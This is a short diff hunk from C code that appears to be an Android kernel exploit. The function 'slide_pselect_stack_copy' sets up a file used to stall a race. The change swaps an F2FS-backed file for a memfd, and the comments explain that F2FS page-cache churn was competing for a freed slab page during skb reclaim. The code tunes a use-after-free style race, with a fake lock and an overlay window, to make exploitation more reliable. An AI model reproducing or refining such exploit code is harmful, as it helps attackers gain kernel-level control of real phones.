@@ -427,8 +427,14 @@ void slide_pselect_stack_copy(void) {
   // MUNCH res-race: out is file-backed mmap so global 15..29 (res_in/res_out/res_ex)
   // Wtrwx fallback: try /sdcard/Download first (F2FS latency), then /data/local/tmp
   size_t page_size = 4096;
-  const char *stall_path = "/sdcard/Download/ionstack_out.page";
-  int stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
+  /* KIP-sampler forensics: crash sites were f2fs_fsync_node_pages /
+   * radix_tree_next_chunk — the F2FS stall file's own page-cache churn
+   * competes for the freed slab page our skb reclaim wants, and on a
+   * lost race the walk's fake_lock lands in live F2FS/radix structures.
+   * Stall on tmpfs (memfd) instead: same DONTNEED-eviction faults for
+   * the overlay window, zero F2FS competition. */
+  int stall_fd = (int)syscall(__NR_memfd_create, "ionstack_out", 0);
+  const char *stall_path = "memfd:ionstack_out";
   if (stall_fd < 0) {
     stall_path = "/data/local/tmp/ionstack_out.page";
     stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
